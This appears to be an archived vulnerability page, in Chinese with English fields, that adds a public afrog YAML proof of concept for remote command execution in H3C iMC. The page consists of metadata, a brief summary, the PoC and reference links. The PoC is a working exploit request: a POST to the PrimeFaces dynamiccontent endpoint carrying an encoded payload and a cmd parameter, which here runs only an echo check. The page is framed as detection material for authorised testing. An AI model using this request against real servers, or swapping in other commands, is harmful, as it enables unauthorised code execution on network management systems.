@@ -1,0 +1,90 @@
+---
+title: 'h3c-imc-rce: H3C imc RCE'
+cve: ''
+severity: 高危
+type: ''
+product: h3c imc
+published: '2025-08-01'
+poc: Public
+language: yaml
+source: https://github.com/zan8in/afrog/blob/main/pocs/afrog-pocs/vulnerability/h3c-imc-rce.yaml
+biupoc_url: https://poc.biu.life/ti/p-hXLOIvG91mckiLVf6bCGoVVdPTdVUL_WUsOCHdvs0gh0WJqJ1etZ51ltWesw
+references:
+- https://www.vulncheck.com/advisories/h3c-intelligent-management-center-rce
+- https://github.com/emadshanab/goby-poc/blob/main/H3C-IMC-PrimeFaces-5.x-Arbitrary-command-execution-vulnerability.json
+- https://s4e.io/tools/h3c-imc-remote-code-execution
+- https://www.tenable.com/plugins/nessus/93079
+- https://github.com/ahisec/nuclei-tps/blob/main/http/vulnerabilities/h3c/h3c-selfservice-flexfileupload-fileupload.yaml
+- https://blog.csdn.net/2401_86120759/article/details/143122878
+- https://cloud.tencent.com/developer/article/2395783
+- https://github.com/emadshanab/goby-poc/blob/main/H3C-IMC-dynamiccontent.properties.xhtm-RCE.json
+- https://cn-sec.com/archives/3154248.html
+- https://forum.90sec.com/t/topic/1986?page=3
+- https://github.com/Co5mos/nuclei-tps/blob/main/http/vulnerabilities/h3c/h3c-imc-rce.yaml
+- https://www.exploit-db.com/exploits/44648
+---
+
+# h3c-imc-rce: H3C imc RCE
+
+> 数据来源：[BiuPoC](https://poc.biu.life/ti/p-hXLOIvG91mckiLVf6bCGoVVdPTdVUL_WUsOCHdvs0gh0WJqJ1etZ51ltWesw) ｜ 归档时间：2026-12-09
+> 仅用于安全研究与授权测试，请勿用于未授权访问。
+
+## 概要
+
+- **危害等级**：高危
+- **影响产品**：h3c imc
+- **收录日期**：2025-08-01
+- **PoC 状态**：Public
+
+## 描述
+
+H3C imc RCE vulnerability.
+
+## PoC
+
+```yaml
+id: h3c-imc-rce
+
+info:
+  name: H3C imc RCE
+  author: Print1n
+  severity: high
+  description: |-
+    H3C imc RCE vulnerability.
+  tags: h3c,imc,rce
+  created: 2023/07/25
+
+set:
+  r1: randomLowercase(8)
+  r2: randomLowercase(8)
+  r3: randomLowercase(8)
+  r4: randomLowercase(8)
+rules:
+  r0:
+    request:
+      method: POST
+      path: /imc/javax.faces.resource/dynamiccontent.properties.xhtml
+      body: |
+        pfdrt=sc&ln=primefaces&pfdrid=uMKljPgnOTVxmOB%2BH6%2FQEPW9ghJMGL3PRdkfmbiiPkUDzOAoSQnmBt4dYyjvjGhVqupdmBV%2FKAe9gtw54DSQCl72JjEAsHTRvxAuJC%2B%2FIFzB8dhqyGafOLqDOqc4QwUqLOJ5KuwGRarsPnIcJJwQQ7fEGzDwgaD0Njf%2FcNrT5NsETV8ToCfDLgkzjKVoz1ghGlbYnrjgqWarDvBnuv%2BEo5hxA5sgRQcWsFs1aN0zI9h8ecWvxGVmreIAuWduuetMakDq7ccNwStDSn2W6c%2BGvDYH7pKUiyBaGv9gshhhVGunrKvtJmJf04rVOy%2BZLezLj6vK%2BpVFyKR7s8xN5Ol1tz%2FG0VTJWYtaIwJ8rcWJLtVeLnXMlEcKBqd4yAtVfQNLA5AYtNBHneYyGZKAGivVYteZzG1IiJBtuZjHlE3kaH2N2XDLcOJKfyM%2FcwqYIl9PUvfC2Xh63Wh4yCFKJZGA2W0bnzXs8jdjMQoiKZnZiqRyDqkr5PwWqW16%2FI7eog15OBl4Kco%2FVjHHu8Mzg5DOvNevzs7hejq6rdj4T4AEDVrPMQS0HaIH%2BN7wC8zMZWsCJkXkY8GDcnOjhiwhQEL0l68qrO%2BEb%2F60MLarNPqOIBhF3RWB25h3q3vyESuWGkcTjJLlYOxHVJh3VhCou7OICpx3NcTTdwaRLlw7sMIUbF%2FciVuZGssKeVT%2FgR3nyoGuEg3WdOdM5tLfIthl1ruwVeQ7FoUcFU6RhZd0TO88HRsYXfaaRyC5HiSzRNn2DpnyzBIaZ8GDmz8AtbXt57uuUPRgyhdbZjIJx%2FqFUj%2BDikXHLvbUMrMlNAqSFJpqoy%2FQywVdBmlVdx%2BvJelZEK%2BBwNF9J4p%2F1fQ8wJZL2LB9SnqxAKr5kdCs0H%2FvouGHAXJZ%2BJzx5gcCw5h6%2Fp3ZkZMnMhkPMGWYIhFyWSSQwm6zmSZh1vRKfGRYd36aiRKgf3AynLVfTvxqPzqFh8BJUZ5Mh3V9R6D%2FukinKlX99zSUlQaueU22fj2jCgzvbpYwBUpD6a6tEoModbqMSIr0r7kYpE3tWAaF0ww4INtv2zUoQCRKo5BqCZFyaXrLnj7oA6RGm7ziH6xlFrOxtRd%2BLylDFB3dcYIgZtZoaSMAV3pyNoOzHy%2B1UtHe1nL97jJUCjUEbIOUPn70hyab29iHYAf3%2B9h0aurkyJVR28jIQlF4nT0nZqpixP%2Fnc0zrGppyu8dFzMqSqhRJgIkRrETErXPQ9sl%2BzoSf6CNta5ssizanfqqCmbwcvJkAlnPCP5OJhVes7lKCMlGH%2BOwPjT2xMuT6zaTMu3UMXeTd7U8yImpSbwTLhqcbaygXt8hhGSn5Qr7UQymKkAZGNKHGBbHeBIrEdjnVphcw9L2BjmaE%2BlsjMhGqFH6XWP5GD8FeHFtuY8bz08F4Wjt5wAeUZQOI4rSTpzgssoS1vbjJGzFukA07ahU%3D&cmd=echo%20{{r1}}${{{r2}}}{{r3}}^{{r4}}
+    expression: response.status == 200 && (response.body.bcontains(bytes(r1 + r3 + "^" + r4)) || response.body.bcontains(bytes(r1 + "${" + r2 + "}" + r3 + r4)))
+expression: r0()
+```
+
+独立文件：[`pocs/2025/2025_h3c-imc-rce-h3c-imc-rce.yaml`](../../pocs/2025/2025_h3c-imc-rce-h3c-imc-rce.yaml)
+
+
+## 参考链接
+
+- 来源：https://github.com/zan8in/afrog/blob/main/pocs/afrog-pocs/vulnerability/h3c-imc-rce.yaml
+- https://www.vulncheck.com/advisories/h3c-intelligent-management-center-rce
+- https://github.com/emadshanab/goby-poc/blob/main/H3C-IMC-PrimeFaces-5.x-Arbitrary-command-execution-vulnerability.json
+- https://s4e.io/tools/h3c-imc-remote-code-execution
+- https://www.tenable.com/plugins/nessus/93079
+- https://github.com/ahisec/nuclei-tps/blob/main/http/vulnerabilities/h3c/h3c-selfservice-flexfileupload-fileupload.yaml
+- https://blog.csdn.net/2401_86120759/article/details/143122878
+- https://cloud.tencent.com/developer/article/2395783
+- https://github.com/emadshanab/goby-poc/blob/main/H3C-IMC-dynamiccontent.properties.xhtm-RCE.json
+- https://cn-sec.com/archives/3154248.html
+- https://forum.90sec.com/t/topic/1986?page=3
+- https://github.com/Co5mos/nuclei-tps/blob/main/http/vulnerabilities/h3c/h3c-imc-rce.yaml
+- https://www.exploit-db.com/exploits/44648
